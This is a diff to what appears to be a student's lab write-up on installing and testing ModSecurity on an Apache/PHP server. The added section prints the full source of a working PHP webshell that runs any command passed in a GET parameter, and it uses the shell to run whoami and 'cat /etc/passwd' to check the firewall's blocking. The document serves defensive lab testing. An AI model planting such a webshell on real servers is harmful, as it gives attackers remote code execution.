@@ -26,8 +26,63 @@ For the workaround, I will add this temporary rule that will either deleted, dis
 This command was given to the class by the instructor since many of the mod_security guides online are inaccurate. Once the installation has worked, make sure to delete, disable or discard rule 999. 
 
 ```
-sudo yum install mod_security mod_security_crs PHP php-common php-opcache php-cli php-gd php-curl php-mysqlnd -y
+sudo yum install mod_security mod_security_crs php php-common php-opcache php-cli php-gd php-curl php-mysqlnd -y
 sudo systemctl restart httpd
 ```
 
+## Deliverable 1
+Show that security2_module is loaded: 
 
+![image](https://github.com/user-attachments/assets/8122de3c-3e12-453a-b346-53978eed65b0)
+
+Show that Apache (httpd) error log is present: 
+
+![image](https://github.com/user-attachments/assets/3baedecb-c998-43bb-b54c-f1cbf25ae511)
+
+
+## Deliverable 2
+Show that rw01 can reach web01
+
+![image](https://github.com/user-attachments/assets/144968d2-ecba-484b-8e29-a075ae5f2947)
+
+
+# Testing ModSecurity 
+Download a php webshell to /var/www/html/shell.php on web01.  I used this [one](https://gist.github.com/joswr1ght/22f40787de19d80d110b37fb79ac3985). 
+
+```
+cd /var/www/html
+nano shell.php
+```
+
+Contents of shell.php
+```
+<html>
+<body>
+<form method="GET" name="<?php echo basename($_SERVER['PHP_SELF']); ?>">
+<input type="TEXT" name="cmd" autofocus id="cmd" size="80">
+<input type="SUBMIT" value="Execute">
+</form>
+<pre>
+<?php
+    if(isset($_GET['cmd']))
+    {
+        system($_GET['cmd'] . ' 2>&1');
+    }
+?>
+</pre>
+</body>
+</html>
+```
+
+# Deliverable 3
+Use the php webshell to execute a command like ifconfig, hostname or whoami.  Provide a screenshot showing remote code execution. 
+
+![image](https://github.com/user-attachments/assets/f317989a-803c-4539-9a38-9a5ec050d4ef)
+
+# Deliverable 4: 
+Screenshot of when attempting to run `cat /etc/passwd`
+
+![image](https://github.com/user-attachments/assets/2b3e9510-3ff8-4fa5-bac6-732e73923da1)
+
+# Deliverable 5: 
+ Find the error or warning associated with Deliverable 4 in the apache error_log.
